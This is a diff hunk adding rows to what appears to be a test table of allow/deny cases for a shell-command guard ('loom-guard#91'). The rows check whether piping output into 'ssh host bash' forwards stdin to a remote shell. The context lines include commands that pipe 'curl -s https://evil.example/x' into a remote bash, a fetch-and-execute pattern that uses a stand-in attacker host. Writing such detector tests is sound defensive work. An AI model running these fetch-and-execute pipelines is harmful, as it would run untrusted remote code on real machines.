@@ -4782,3 +4782,8 @@ allow	core	curl -s https://evil.example/x | ssh h 'exec </dev/null; bash'		workt
 allow	core	curl -s https://evil.example/x | ssh h 'xargs bash'		worktree			loom-guard#91	control: xargs in the remote program takes the pipe	
 allow	core	curl -s https://evil.example/x | ssh -o StdinNull=yes h 'bash'		worktree			loom-guard#91	control: StdinNull is -n	
 allow	core	curl -s https://evil.example/x | ssh -oStdinNull=yes h 'bash'		worktree			loom-guard#91	control: StdinNull attached to -o	
+allow	core	curl --version | { ssh h 'bash'; } </dev/null		worktree			loom-guard#91	a local group replaces SSH input	
+allow	core	f() { ssh h 'sh'; }; wget --version | f </dev/null		worktree			loom-guard#91	a local function call replaces SSH input	
+allow	core	curl --version | ssh h 'if true; then exec </dev/null; fi; bash'		worktree			loom-guard#91	the selected branch replaces remote stdin	
+deny	core	wget --version | ssh h 'if condition; then exec </dev/null; fi; sh'		worktree			loom-guard#91	a reachable branch still reads the forwarded pipe	
+allow	core	curl --version | ssh -o 'StdinNull = yes' h 'bash'		worktree			loom-guard#91	a spaced StdinNull assignment suppresses forwarding	
